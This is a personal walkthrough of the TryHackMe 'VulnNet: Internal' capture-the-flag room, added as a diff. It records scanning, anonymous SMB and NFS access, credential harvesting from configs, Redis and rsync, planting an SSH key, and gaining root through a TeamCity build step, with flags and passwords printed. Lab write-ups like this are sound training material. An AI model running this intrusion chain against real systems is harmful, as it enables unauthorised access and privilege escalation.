@@ -1,0 +1,157 @@
+https://tryhackme.com/room/vulnnetinternal
+
+Machine IP: 10.145.142.217
+Attack Machine: Kali VM on host machine with OpenVPN profile
+
+# commands
+## comments
+------------------------------------------------------------------------------------------------
+Q: What is the services flag? (services.txt)
+A: 
+
+nmap -A -T5 10.145.142.217
+
+## PORT     STATE    SERVICE     VERSION
+## 22/tcp   open     ssh         OpenSSH 8.2p1 Ubuntu 4ubuntu0.13 (Ubuntu Linux; protocol 2.0)
+## | ssh-hostkey: 
+## |   3072 23:b4:56:09:f3:3b:79:b3:2e:53:a9:08:cd:5a:54:0d (RSA)
+## |   256 82:f2:2a:81:32:96:f1:2c:32:9f:59:39:7d:7d:98:a7 (ECDSA)
+## |_  256 a6:03:d5:c7:b0:3a:4c:f4:77:2e:1a:3e:5f:e7:72:78 (ED25519)
+## 111/tcp  open     rpcbind     2-4 (RPC #100000)
+## | rpcinfo: 
+## |   program version    port/proto  service
+## |_  100021  4          36733/tcp6  nlockmgr
+## 139/tcp  open     netbios-ssn Samba smbd 4
+## 445/tcp  open     netbios-ssn Samba smbd 4
+## 873/tcp  open     rsync       (protocol version 31)
+## 2049/tcp open     nfs         3-4 (RPC #100003)
+## 9090/tcp filtered zeus-admin
+## Device type: general purpose|phone
+## Running (JUST GUESSING): Linux 5.X|6.X|4.X (96%), Google Android 10.X|11.X|12.X (93%)
+## OS CPE: cpe:/o:linux:linux_kernel:5 cpe:/o:linux:linux_kernel:6 cpe:/o:linux:linux_kernel:4 cpe:/o:google:android:10 cpe:/o:google:android:11 cpe:/o:google:android:12 cpe:/o:linux:linux_kernel:5.4
+## Aggressive OS guesses: Linux 5.14 - 6.8 (96%), Linux 4.15 - 5.19 (96%), Linux 4.15 (96%), Linux 5.4 - 5.15 (96%), Android 10 - 12 (Linux 4.14 - 4.19) (93%), Android 10 - 11 (Linux 4.9 - 4.14) (92%), Android 12 (Linux 5.4) (92%), Android 9 - 11 (Linux 4.9 - 4.14) (92%), Linux 2.6.32 (92%), Linux 2.6.39 - 3.2 (92%)
+## No exact OS matches for host (test conditions non-ideal).
+## Network Distance: 3 hops
+## Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+## 
+## Host script results:
+## |_nbstat: NetBIOS name: , NetBIOS user: <unknown>, NetBIOS MAC: <unknown> (unknown)
+## | smb2-security-mode: 
+## |   3.1.1: 
+## |_    Message signing enabled but not required
+## | smb2-time: 
+## |   date: 2026-11-30T23:17:54
+## |_  start_date: N/A
+
+# enum4linux -a 10.145.142.217
+## We see a 'shares' share that seems open, let's connect to it from our file manager
+## Open file manager and enter: smb://10.145.142.217/shares
+## log in with anonymous
+## drill down into temp and open services.txt
+
+Q: What is the internal flag? ("internal flag")
+A: THM{ff8e518addbbddb74531a724236a8221}
+
+# showmount -e 10.145.142.217
+## Export list for 10.145.142.217:
+## /opt/conf *
+
+# mkdir -p ./temp
+# sudo mount -t nfs 10.145.142.217:/opt/conf ./temp
+# cd temp
+# find . -type f
+# grep -riE 'pass|secret|key|toekn|cred|auth' . 2>/dev/null
+
+## ./redis/redis.conf:requirepass "B65Hx562F@ggAZ@F"
+
+# redis-cli -h 10.145.142.217 -a 'B65Hx562F@ggAZ@F'
+# INFO
+# KEYS *
+
+## 1) "tmp"
+## 2) "marketlist"
+## 3) "internal flag"
+## 4) "int"
+## 5) "authlist"
+## We're definitely interested in the "internal flag", which should be the answer to question 2, and the "authlist".
+
+# type "internal flag"
+# get "internal flag"
+
+Q: What is the user flag? (user.txt)
+A: THM{da7c20696831f253e0afaca8b83c07ab}
+
+# type authlist
+# lrange authlist 0 -1
+## 1) "QXV0aG9yaXphdGlvbiBmb3IgcnN5bmM6Ly9yc3luYy1jb25uZWN0QDEyNy4wLjAuMSB3aXRoIHBhc3N3b3JkIEhjZzNIUDY3QFRXQEJjNzJ2Cg=="
+## Looks like base 64, after decoded it:
+## Authorization for rsync://rsync-connect@127.0.0.1 with password Hcg3HP67@TW@Bc72v
+# exit
+
+# rsync --list-only rsync://rsync-connect@10.145.142.217/
+## files           Necessary home interaction
+# rsync --list-only rsync://rsync-connect@10.145.142.217/files
+# Hcg3HP67@TW@Bc72v
+## drwxr-xr-x          4,096 2026/11/30 18:15:25 .
+## drwxr-xr-x          4,096 2025/06/28 12:16:36 ssm-user
+## drwxr-xr-x          4,096 2021/02/06 07:49:29 sys-internal
+## drwxr-xr-x          4,096 2026/11/30 18:15:26 ubuntu
+
+## Make sure we get out of the mounted folder and back into our project folder
+# rsync -av rsync://rsync-connect@10.145.142.217/files ./loot/
+# cd loot/
+# cd sys-internal
+# cat user.txt
+
+Q: What is the root flag? (root.txt)
+A: THM{e8996faea46df09dba5676dd271c60bd}
+
+## We need to get on the machine before escalating privs
+## Get in the project folder on your machine, i.e. ~/VulnNet-Internal
+# ssh-keygen -t ed25519 -f ./vulnnet_key
+# mv vulnnet_key.pub /loot/sys-internal/.ssh/authorized_keys
+# export RSYNC_PASSWORD='Hcg3HP67@TW@Bc72v'
+# rsync -av .ssh rsync://rsync-connect@10.145.142.217/<home-module>/
+# ssh sys-internal@10.145.142.217 -i vulnnet_key
+# yes
+
+# sudo -l
+## nothing
+# find / -perm -4000 -type -f 2>/dev/null
+## nothing
+
+# ss -tlnp
+## Two important lines, we're looking for services that run internal only, aka ones that run as admin and aren't visible to our external scan
+## State    Recv-Q       Send-Q       Local Address:Port        Peer Address:Port       Process                                                                                                       
+## LISTEN      0            1            [::ffff:127.0.0.1]:8105   *:*                                                                        
+## LISTEN      0            100          [::ffff:127.0.0.1]:8111   *:*                                                       
+
+## We'll use port 8111
+# exit
+
+# ssh -i ./vulnnet_key -L 8111:127.0.0.1:8111 sys-internal@10.145.142.217
+
+## Back on host machine
+## visit: http://localhost:8111
+## Follow that super user login link
+## On 10.145.142.217 box
+# grep -r "Super user" / 2>/dev/null
+
+## /TeamCity/logs/catalina.out:[TeamCity] Super user authentication token: 3751200522558082653 (use empty username with the token as the password to access the server)
+## Very cool that it publishes that code to it's logs, huh?
+## Create a new project, name it whatever
+## Create a new build configuration, name it whatever, skip the extra stuff
+## Add build steps
+## choose command line and add the following
+## id
+## hostname
+## cat /root/root.txt
+## [02:33:18]Step 1/1: Command Line
+## [02:33:18][Step 1/1] Starting: /TeamCity/buildAgent/temp/agentTmp/custom_script4466616517329227692
+## [02:33:18][Step 1/1] in directory: /TeamCity/buildAgent/work/2b35ac7e0452d98f
+## [02:33:19][Step 1/1] uid=0(root) gid=0(root) groups=0(root)
+## [02:33:19][Step 1/1] ip-10-145-142-217
+## [02:33:19][Step 1/1] THM{e8996faea46df09dba5676dd271c60bd}
+## [02:33:19][Step 1/1] Process exited with code 0
+
+## Very cool, need to read up on redis-cli and more on teamcity as these were new concepts to me.  awesome though
